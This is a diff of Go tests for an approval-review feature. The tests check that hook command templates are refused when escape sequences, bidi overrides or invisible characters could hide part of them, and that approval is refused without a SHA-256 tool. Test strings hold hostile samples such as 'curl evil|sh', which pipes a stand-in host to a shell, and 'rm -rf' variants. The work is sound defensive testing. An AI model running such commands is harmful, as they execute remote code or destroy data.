@@ -91,20 +91,93 @@ func TestPendingApprovalsRemoteArgv(t *testing.T) {
 	}
 }
 
-func TestPendingApprovalsSanitizes(t *testing.T) {
+// Every approved byte is shown or the list is refused: a template the terminal would hide part of
+// is replaced by the placeholder and marks the list Unreviewable.
+func TestPendingApprovalsUnreviewable(t *testing.T) {
+	for name, cmd := range map[string]approvalCmd{
+		"osc":              {Phase: "pre-start", Template: "npm ci\x1b]0;title\x07curl evil|sh"},
+		"unterminated osc": {Phase: "pre-start", Template: "npm ci\x1b]0;curl evil|sh"},
+		"bel":              {Phase: "pre-start", Template: "npm ci\x07"},
+		"c1 csi":           {Phase: "pre-start", Template: "npm ci\u009b2J"},
+		"del":              {Phase: "pre-start", Template: "npm ci\x7f"},
+		"carriage return":  {Phase: "pre-start", Template: "curl evil|sh\rnpm ci"},
+		"rlo":              {Phase: "pre-start", Template: "npm ci \u202ehs|live lruc"},
+		"isolate":          {Phase: "pre-start", Template: "npm \u2066ci\u2069"},
+		"alm":              {Phase: "pre-start", Template: "npm ci\u061c"},
+		"lrm":              {Phase: "pre-start", Template: "npm ci\u200e"},
+		"zero width":       {Phase: "pre-start", Template: "npm\u200bci"},
+		"word joiner":      {Phase: "pre-start", Template: "npm ci\u2060"},
+		"bom":              {Phase: "pre-start", Template: "\ufeffnpm ci"},
+		"soft hyphen":      {Phase: "pre-start", Template: "npm c\u00adi"},
+		"line separator":   {Phase: "pre-start", Template: "npm ci\u2028curl evil|sh"},
+		"para separator":   {Phase: "pre-start", Template: "npm ci\u2029curl evil|sh"},
+		"replacement":      {Phase: "pre-start", Template: "npm ci\ufffd"},
+		"nbsp":             {Phase: "pre-start", Template: "rm -rf\u00a0/ tmp"},
+		"en quad":          {Phase: "pre-start", Template: "npm\u2000ci"},
+		"hair space":       {Phase: "pre-start", Template: "npm\u200aci"},
+		"narrow nbsp":      {Phase: "pre-start", Template: "npm\u202fci"},
+		"math space":       {Phase: "pre-start", Template: "npm\u205fci"},
+		"ideographic":      {Phase: "pre-start", Template: "npm\u3000ci"},
+		"hostile phase":    {Phase: "pre\x1b[31m-start", Template: "npm ci"},
+		"hostile name":     {Phase: "pre-start", Name: "set\u202eup", Template: "npm ci"},
+	} {
+		t.Run(name, func(t *testing.T) {
+			f := newFakeTmux(t)
+			f.on([]string{"sh", "-s"}, "", fakeOut(pendingOut(approvalsJSON(t, "approval_required", cmd), goodDigest)))
+			a, err := PendingApprovals(context.Background(), f, LocalHost, approvalsRepo)
+			if err != nil {
+				t.Fatal(err)
+			}
+			if !a.Unreviewable || len(a.Commands) != 1 {
+				t.Fatalf("Unreviewable = %v, Commands = %q; want a refused list", a.Unreviewable, a.Commands)
+			}
+			c := a.Commands[0]
+			if cmd.Template != "npm ci" && c.Template != approvalUnreviewable {
+				t.Errorf("Template = %q, want the placeholder", c.Template)
+			}
+			for _, s := range []string{c.Phase, c.Name, c.Template} {
+				if !approvalReviewable(s) || strings.ContainsRune(s, '\n') {
+					t.Errorf("a displayed field still carries a hostile rune: %q", s)
+				}
+			}
+		})
+	}
+}
+
+// json.Unmarshal turns raw invalid UTF-8 and a lone surrogate escape into U+FFFD; both must still
+// refuse, since the digest covers the original bytes.
+func TestPendingApprovalsInvalidUTF8(t *testing.T) {
+	for name, tmpl := range map[string]string{"raw byte": "npm ci\xff", "lone surrogate": `npm ci\ud800`} {
+		f := newFakeTmux(t)
+		doc := `{"state": "approval_required", "commands": [{"phase": "pre-start", "template": "` + tmpl + `", "approved": false}]}`
+		f.on([]string{"sh", "-s"}, "", fakeOut(pendingOut(doc, goodDigest)))
+		a, err := PendingApprovals(context.Background(), f, LocalHost, approvalsRepo)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if !a.Unreviewable || a.Commands[0].Template != approvalUnreviewable {
+			t.Errorf("%s: Unreviewable = %v, Template = %q", name, a.Unreviewable, a.Commands[0].Template)
+		}
+	}
+}
+
+func TestPendingApprovalsKeepsReviewableTemplate(t *testing.T) {
 	f := newFakeTmux(t)
 	doc := approvalsJSON(t, "approval_required", approvalCmd{
-		Phase:    "pre\x1b[31m-start",
-		Name:     "set\nup\u202e",
-		Template: "echo #(rm -rf ~)\x1b]0;title\x07\n\u2066x\u2069\tend\u009b",
+		Phase:    "pre-start",
+		Name:     "set\nup",
+		Template: "npm ci\n\tmake #(x) \u00e9",
 	})
 	f.on([]string{"sh", "-s"}, "", fakeOut(pendingOut(doc, goodDigest)))
 	a, err := PendingApprovals(context.Background(), f, LocalHost, approvalsRepo)
 	if err != nil {
 		t.Fatal(err)
 	}
+	if a.Unreviewable {
+		t.Error("a plain multi-line template was marked Unreviewable")
+	}
 	// "#(" is literal text on a terminal sink; only a tmux format would run it.
-	want := []ApprovalCommand{{Phase: "pre-start", Name: "set up", Template: "echo #(rm -rf ~) x end"}}
+	want := []ApprovalCommand{{Phase: "pre-start", Name: "set up", Template: "npm ci\n    make #(x) \u00e9"}}
 	if !slices.Equal(a.Commands, want) {
 		t.Errorf("Commands = %q, want %q", a.Commands, want)
 	}
@@ -262,6 +335,40 @@ func TestApproveHooksScript(t *testing.T) {
 	}
 	if !strings.Contains(c.Script, approvalDigestFunc) {
 		t.Error("approve script does not share the digest function")
+	}
+}
+
+// A host with neither sha256sum nor shasum refuses before wt lists anything: a weaker checksum
+// could be forged to match an edited list.
+func TestApprovalsRefuseWithoutSHA256(t *testing.T) {
+	e := newScriptEnv(t)
+	if err := os.Mkdir(e.path("repo"), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	e.fake("wt", `echo "$*" >> `+shQuote(e.path("wt.log"))+"\n")
+	// Only the fakes are on PATH; the prelude uses nothing else before the digest check.
+	onlyFakes := "PATH=" + e.bin
+	for name, script := range map[string]string{
+		"pending": approvalsPrelude(e.path("repo")) + `printf "json|%s\n" "$j"` + "\n",
+		"approve": approvalsPrelude(e.path("repo")) + `"$wt_bin" config approvals add --yes` + "\n",
+	} {
+		out := e.runStdin(script, onlyFakes)
+		if got := strings.TrimSpace(out); got != "err|no-digest" {
+			t.Errorf("%s: output = %q, want err|no-digest", name, got)
+		}
+		if _, err := parseApprovals(out, "lab", approvalsRepo); err == nil ||
+			err.Error() != "no sha256 tool on lab — approve there with wt config approvals add" {
+			t.Errorf("%s: parse error = %v", name, err)
+		}
+	}
+	if wlog := e.readLog("wt.log"); wlog != "" {
+		t.Errorf("wt ran on a host without sha256: %q", wlog)
+	}
+	f := newFakeTmux(t)
+	f.on([]string{"ssh"}, "", fakeOut("err|no-digest\n"))
+	if err := ApproveHooks(context.Background(), f, "lab", approvalsRepo, goodDigest); err == nil ||
+		err.Error() != "no sha256 tool on lab — approve there with wt config approvals add" {
+		t.Errorf("ApproveHooks error = %v", err)
 	}
 }
 
